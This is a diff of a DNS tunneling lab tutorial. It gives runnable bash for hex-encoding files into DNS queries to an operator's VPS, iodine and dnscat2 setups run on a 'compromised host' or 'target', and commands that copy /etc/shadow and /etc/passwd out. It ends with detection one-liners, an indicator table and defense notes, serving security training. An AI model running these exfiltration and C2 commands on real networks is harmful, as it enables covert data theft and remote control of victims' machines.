@@ -2,247 +2,292 @@
 
 ## Overview
 
-DNS is almost never blocked — firewalls allow outbound UDP 53. DNS tunneling hides data inside DNS queries and responses. Against your **own DNS server or VPS**.
+DNS is almost never blocked — firewalls allow outbound UDP 53. DNS tunneling hides data and command traffic inside DNS queries and responses. This lab covers exfiltration and full IP-over-DNS tunnels against your own infrastructure.
+
+**WARNING: Only tunnel through your own DNS server or VPS. Unauthorized DNS tunneling is illegal.**
 
 ---
 
 ## 1. How DNS Tunneling Works
 
 ```
-Data → Encode → subdomain queries → DNS server → Decode → Data
-                                    ↓
-                              Your controlled DNS
+Client → Encoded data as subdomain → DNS query → Your DNS Server → Decode → Data
+                                                ↓
+                                         Controlled by you
 ```
 
-Each DNS query looks like: `data1234.your-domain.com`
+Each query looks like: `<hex-chunk>.your-domain.com`
 
-To an observer, it's just DNS lookups. To you, the subdomain contains exfiltrated data.
+To an observer, it's just DNS lookups. To you, subdomains carry exfiltrated data.
 
 ---
 
-## 2. Simple Data Exfiltration via DNS
+## 2. Manual DNS Exfiltration
 
-### Manual — using `host` command
-
-```bash
-# Basic exfiltration — one character per query
-for char in $(echo -n "secret_data" | xxd -p | fold -w2); do
-    host "$char.your-domain.com"
-    sleep 0.1
-done
-```
-
-### On your server — capture queries
-
-```bash
-# On your DNS server (VPS), listen for the queries
-sudo tcpdump -ni any port 53 | grep "your-domain.com"
-```
-
-### Full file exfiltration
+### Encode and send a file
 
 ```bash
 #!/bin/bash
-# exfil_dns.sh — Exfiltrate a file via DNS queries
+# exfil_dns.sh — Exfiltrate a file over DNS (hex-encoded, DNS-safe)
+DOMAIN="your-domain.com"
+SERVER="YOUR_VPS_IP"
 
-FILE=$1
-DOMAIN="your-domain.com"  # Replace with your domain
-DNS_SERVER="YOUR_VPS_IP"
-
-if [ -z "$FILE" ]; then
-    echo "Usage: $0 /path/to/file"
+if [ -z "$1" ]; then
+    echo "Usage: $0 <file>"
     exit 1
 fi
 
-echo "[*] Exfiltrating $FILE via DNS..."
+# Convert file to hex (DNS-safe — no base64 /+= chars)
+HEXDATA=$(xxd -p "$1" | tr -d '\n')
 
-# Base64 encode, chunk, and send
-base64 "$FILE" | fold -w 32 | while read chunk; do
-    # DNS TXT query — the server can log this
-    nslookup -type=TXT "$chunk.$DOMAIN" $DNS_SERVER 2>/dev/null
-    sleep 0.05
+# Send in chunks (max 57 chars to fit under 63-char label limit)
+CHUNK_SIZE=57
+echo "$HEXDATA" | fold -w $CHUNK_SIZE | while read -r chunk; do
+    host -t A "$chunk.$DOMAIN" "$SERVER" 2>&1 > /dev/null
+    sleep 0.1
 done
 
-# Signal end of file
-nslookup -type=TXT "EOF.$DOMAIN" $DNS_SERVER 2>/dev/null
+# Signal end
+host -t A "EOF.$DOMAIN" "$SERVER" 2>&1 > /dev/null
 echo "[+] Exfiltration complete"
 ```
 
-### On your VPS — collect data
+### Capture on your VPS
 
 ```bash
-# Capture the exfiltrated chunks
+# Capture all DNS queries to your domain
 sudo tcpdump -ni any port 53 -w dns_exfil.pcap
 
-# Extract and decode (after capture)
-tshark -r dns_exfil.pcap -Y "dns.qry.type == 16" -T fields -e dns.qry.name | \
-  grep "\.$DOMAIN" | sed "s/\.$DOMAIN//" | head -n -1 > /tmp/received_chunks.txt
+# Extract and decode captured chunks
+tshark -r dns_exfil.pcap -Y "dns.flags.response == 0" \
+  -T fields -e dns.qry.name | grep "\.$DOMAIN" | \
+  cut -d. -f1 | grep -v "^EOF$" > /tmp/chunks.txt
 
 # Reassemble
-cat /tmp/received_chunks.txt | tr -d '\n' | base64 -d > recovered_file
+cat /tmp/chunks.txt | tr -d '\n' | xxd -r -p > recovered_file
+
+# Verify original and recovered match
+md5sum "$original_file" recovered_file
+```
+
+### Verify: test with a small string
+
+```bash
+# On client
+echo -n "SECRET_DATA_TEST" | xxd -p | fold -w 57 | while read chunk; do
+    host -t A "$chunk.your-domain.com" 8.8.8.8
+done
+
+# On server, capture with tcpdump, then extract and decode
 ```
 
 ---
 
-## 3. DNS Tunneling with dnscat2
+## 3. Iodine — Full IP-over-DNS Tunnel
 
-### Server (your VPS)
+Iodine creates a virtual network interface, routing full IP traffic through DNS. You get TCP, UDP, SSH, SCP — everything — over port 53.
 
-```bash
-git clone https://github.com/iagox86/dnscat2.git
-cd dnscat2/server
-sudo gem install bundler
-bundle install
-ruby dnscat2.rb your-domain.com --dns domain=your-domain.com,host=0.0.0.0,port=53
-```
-
-### Client (on compromised host)
-
-```bash
-# Windows
-dnscat2-v0.07-client-win32.exe --dns server=YOUR_VPS_IP
-
-# Linux
-git clone https://github.com/iagox86/dnscat2.git
-cd dnscat2/client
-make
-./dnscat2 --dns server=YOUR_VPS_IP
-```
-
-### Interact with sessions
-
-```
-dnscat2> window -i 1
-Session 1:
-  > exec whoami
-  > download /etc/passwd
-  > upload /local/file.ext
-  > shell
-```
-
----
-
-## 4. DNS Tunneling with Iodine
-
-### Server
+### Install
 
 ```bash
 sudo apt install -y iodine
-sudo iodined -f -c -P secretpassword 10.0.0.1 your-domain.com
 ```
 
-### Client
+### Server setup (on your VPS)
 
 ```bash
-sudo iodine -f -P secretpassword YOUR_VPS_IP your-domain.com
+# Requires: a domain delegated to your VPS for DNS
+# Set up NS record: tunnel.your-domain.com → your VPS IP
 
-# Now the client gets a virtual IP 10.0.0.2
-# Full IP traffic through DNS:
-ssh 10.0.0.2
-scp /etc/shadow 10.0.0.2:/tmp/
+# Start iodine server
+sudo iodined -f -c -P "StrongPassword123!" 10.0.0.1 tunnel.your-domain.com
+```
+
+### Client setup (on compromised host)
+
+```bash
+# Connect to the tunnel
+sudo iodine -f -P "StrongPassword123!" YOUR_VPS_IP tunnel.your-domain.com
+
+# Now you have a virtual IP 10.0.0.2 (server is 10.0.0.1)
+# Full IP connectivity through DNS:
+ping 10.0.0.1
+ssh user@10.0.0.1
+scp /etc/shadow user@10.0.0.1:/tmp/
+socat TCP-LISTEN:8080,fork TCP:10.0.0.1:80
+```
+
+### Verify the tunnel is up
+
+```bash
+# On client, check the dns0 interface
+ip addr show dns0
+
+# Ping over the tunnel
+ping -c 3 10.0.0.1
+
+# Measure tunnel bandwidth (typically ~100KB/s upstream)
+dd if=/dev/zero bs=1M count=1 | ssh user@10.0.0.1 'cat > /dev/null'
+```
+
+### Check iodine status
+
+```bash
+sudo iodine -s  # Show tunnel statistics
 ```
 
 ---
 
-## 5. DNS Exfiltration Detection
+## 4. Dnscat2 — Encrypted C2 Tunnel over DNS
 
-### On your own network — detect the tunnel
+Dnscat2 provides an encrypted command-and-control channel over DNS, with file upload/download, shell access, and session management.
+
+### Install server (on your VPS)
 
 ```bash
-# Check for unusually long DNS queries
-sudo tcpdump -ni any port 53 | grep -E '\.{2,}' | head
+sudo apt install -y ruby ruby-dev make gcc
+git clone https://github.com/iagox86/dnscat2.git
+cd dnscat2/server
+sudo gem install bundler:1.17.3
+bundle install
 
-# Count DNS queries per domain
-sudo tcpdump -ni any port 53 -n | grep -oP 'A\?\s+\K[^\s]+' | sort | uniq -c | sort -rn | head -10
-
-# Check for high frequency of TXT queries
-sudo tcpdump -ni any port 53 | grep "TXT" | wc -l
-
-# Large number of queries to a single domain
-sudo tcpdump -ni any port 53 -n | grep -oP '\K[a-z0-9-]+\.[a-z0-9-]+\.[a-z0-9-]+(?=\. )' | \
-  sort | uniq -c | sort -rn | head -10
+# Run the server
+sudo ruby dnscat2.rb your-domain.com --secret "mysecretkey"
 ```
 
-### Detection rules
+### Install client (on target)
 
 ```bash
-# High entropy subdomains (base64-like)
-# DNS queries per minute > threshold (50+ queries/minute)
-# Domain never seen before (DGA detection)
-# Non-standard record types (TXT, NULL, MX instead of A)
-# Response size > 512 bytes (EDNS0 large responses)
+git clone https://github.com/iagox86/dnscat2.git
+cd dnscat2/client
+make
+
+# Connect to server
+./dnscat2 --dns server=YOUR_VPS_IP,port=53 --secret "mysecretkey"
+```
+
+### Session commands (on server)
+
+```
+dnscat2> sessions    # List connected clients
+dnscat2> session -i 1  # Interact with session 1
+Session 1:
+  > help
+  > shell            # Start an interactive shell
+  > exec whoami      # Run a single command
+  > download /etc/passwd  # Download a file
+  > upload /tmp/tool   # Upload a file
+  > listen 4444 127.0.0.1:22  # Port forward
+  > clear             # Clear session
+  > shutdown          # Disconnect client
+```
+
+### Pre-built client binaries
+
+Dnscat2 provides pre-compiled Windows client: `dnscat2-v0.07-client-win32.exe` from the releases page.
+
+---
+
+## 5. Measuring DNS Tunneling Performance
+
+```bash
+# Iodine — test throughput
+dd if=/dev/zero bs=1M count=5 | ssh user@10.0.0.1 'dd of=/dev/null' 2>&1 | grep copied
+
+# Dnscat2 — latency test
+time nslookup test.your-domain.com YOUR_VPS_IP
+
+# Compare vs normal traffic
+# Normal DNS: 50-100 bytes per query
+# Tunneling DNS: 200+ bytes per query, 10-100x frequency
 ```
 
 ---
 
-## 6. Full Lab Script
+## 6. Detecting DNS Tunnels
+
+### Check for anomalies on your network
+
+```bash
+# Unusually long DNS queries (>100 bytes per label)
+sudo tcpdump -ni any port 53 -v 2>/dev/null | grep -oP 'A\?\s+\K\S+' | \
+  awk '{ if (length($1) > 50) print length($1), $1 }' | head
+
+# High query frequency to a single domain
+sudo tcpdump -ni any port 53 -c 200 -n 2>/dev/null | \
+  awk '{print $NF}' | cut -d. -f1-2 | sort | uniq -c | sort -rn | head -10
+
+# Count TXT record queries (most normal DNS uses A/AAAA)
+sudo tcpdump -ni any port 53 2>/dev/null | grep -c "TXT"
+
+# High-entropy subdomain labels (base64-like or hex-like)
+sudo tcpdump -ni any port 53 -X 2>/dev/null | grep -oP '[A-Fa-f0-9]{20,}' | head
+
+# Total DNS query volume per client IP
+sudo tcpdump -ni any port 53 -n -c 500 2>/dev/null | \
+  grep -oP '\d+\.\d+\.\d+\.\d+\.\d+' | sort | uniq -c | sort -rn | head
+```
+
+### Detection indicators
+
+| Indicator | Normal | Tunnel |
+|---|---|---|
+| Query length | < 50 bytes | 100-255 bytes |
+| Queries/min to one domain | 1-10 | 50-500+ |
+| Record types | A, AAAA | TXT, NULL, CNAME, MX |
+| Entropy of subdomains | Low (readable names) | High (random/base64-like) |
+| Response size | < 512 bytes | Up to 4096 (EDNS0) |
+| Unique subdomain count | Low | High (every query unique) |
+
+---
+
+## 7. Full Lab Setup Script
 
 ```bash
 #!/bin/bash
-# DNS tunneling lab
+# DNS tunneling lab setup
 
-DOMAIN=${1:-"example.com"}  # Replace with your domain
-VPS=${2:-"1.2.3.4"}         # Replace with your VPS IP
+DOMAIN=${1}
+VPS=${2}
 
-echo "========================================="
-echo "DNS Tunneling & Exfiltration Lab"
-echo "Domain: $DOMAIN"
-echo "VPS: $VPS"
-echo "========================================="
+echo "=== DNS Tunneling Lab ==="
 
-# 1. Simple DNS exfiltration demo
+# Check tools
+echo "[*] Checking tools..."
+for tool in iodine tcpdump tshark host; do
+    command -v $tool &>/dev/null && echo "  [+] $tool" || echo "  [-] $tool — sudo apt install -y $tool"
+done
+
+# Iodine server (VPS)
 echo ""
-echo "[1] Simple DNS exfiltration..."
-echo "  On VPS:"
-echo "    sudo tcpdump -ni any port 53 -w dns.pcap"
+echo "[1] Iodine server (on VPS):"
+echo "    sudo iodined -f -c -P 'tunnelpass' 10.0.0.1 $DOMAIN"
+
+# Iodine client
 echo ""
-echo "  On target:"
-echo '    for char in $(echo -n "secret" | xxd -p | fold -w2); do'
-echo "      host \"\$char.$DOMAIN\" $VPS"
+echo "[2] Iodine client (on target):"
+echo "    sudo iodine -f -P 'tunnelpass' $VPS $DOMAIN"
+echo "    # Then: ping 10.0.0.1, ssh user@10.0.0.1"
+
+# Manual exfiltration test
+echo ""
+echo "[3] Manual exfiltration test:"
+echo "    echo -n 'SECRET' | xxd -p | while read chunk; do"
+echo "      host \$chunk.$DOMAIN $VPS"
 echo "    done"
 
-# 2. Check if dnscat2 is available
+# Dnscat2
 echo ""
-echo "[2] dnscat2 setup..."
-if [ -d "$HOME/dnscat2" ]; then
-    echo "  dnscat2 found in $HOME/dnscat2"
-else
-    echo "  Install: git clone https://github.com/iagox86/dnscat2.git"
-fi
+echo "[4] Dnscat2:"
+echo "    git clone https://github.com/iagox86/dnscat2.git"
+echo "    Server: ruby dnscat2.rb $DOMAIN"
+echo "    Client: ./dnscat2 --dns server=$VPS"
 
-# 3. Check iodine
+# Detection
 echo ""
-echo "[3] iodine setup..."
-if command -v iodined &>/dev/null; then
-    echo "  iodine installed"
-    echo "  Server: sudo iodined -f -c -P pass 10.0.0.1 $DOMAIN"
-    echo "  Client: sudo iodine -f -P pass $VPS $DOMAIN"
-else
-    echo "  Install: sudo apt install -y iodine"
-fi
-
-# 4. Detection demo
-echo ""
-echo "[4] Detection rules:"
-echo "  High-frequency DNS queries to single domain"
-echo "  Long subdomain labels (>30 chars)"
-echo "  High entropy subdomains"
-echo "  Non-standard record types (TXT, NULL)"
-
-echo ""
-echo "[+] Lab complete."
+echo "[5] Detection test:"
+echo "    sudo tcpdump -ni any port 53 -c 100 | grep -oP 'A\? \K\S+' | awk 'length>40'"
 ```
-
----
-
-## DNS Tunneling vs Detection
-
-| Technique | How it works | Detection |
-|---|---|---|
-| `host` / `nslookup` | Query per chunk | Count queries, long labels |
-| `dnscat2` | Encrypted tunnel over DNS | Traffic analysis, entropy |
-| `iodine` | Full IP tunnel over DNS | Rate analysis, TXT queries |
-| DNS over HTTPS (DoH) | Tunnel in HTTPS to hide | Harder (looks like web traffic) |
 
 ---
 
@@ -250,19 +295,21 @@ echo "[+] Lab complete."
 
 | Tool | Purpose |
 |---|---|
-| `dnscat2` | Encrypted C2 tunnel over DNS |
-| `iodine` | Full IP tunnel over DNS |
+| `iodine` | Full IP-over-DNS tunnel (TCP/UDP through DNS) |
+| `dnscat2` | Encrypted C2 channel over DNS (shell, file transfer, port forward) |
 | `tcpdump` / `tshark` | Capture and analyze DNS traffic |
-| `nslookup` / `dig` / `host` | Simple DNS queries for testing |
-| `dnschef` | Rogue DNS server for MITM |
+| `host` / `nslookup` | Manual DNS queries for exfiltration |
+| `xxd` | Hex encode/decode for DNS-safe data |
+| `md5sum` | Verify file integrity after reassembly |
 
 ---
 
 ## Defense Notes
 
-- **DNS tunneling** is detectable by query rate, label length, entropy, and record type
-- **Block outbound DNS** from non-DNS servers (workstations shouldn't resolve via arbitrary servers)
-- **Use DNS over HTTPS** with a trusted resolver — harder to tunnel through
-- **Monitor DNS query volume** per client — baseline 100s/day, tunneling is 1000s/day
-- **DNS sinkhole** known tunneling domains
-- After this lab: run `tcpdump -ni any port 53` on your network for an hour and see what normal DNS looks like vs a tunnel
+- **Block outbound DNS** from non-DNS servers — workstations should use only your internal resolver
+- **Force DNS-over-HTTPS (DoH)** via a trusted resolver — harder to tunnel through
+- **Monitor query volume** — normal clients make 100s/day, tunnels make 1000s/hour
+- **Alert on high-entropy subdomains** — real domain names are readable; tunnels look random
+- **EDNS0 size monitoring** — most normal DNS fits in 512 bytes; tunnels push to 4096
+- **NIDS rules** (Snort/Suricata) detect iodine and dnscat2 signatures
+- **DNS RPZ (Response Policy Zones)** can sinkhole known tunnel domains
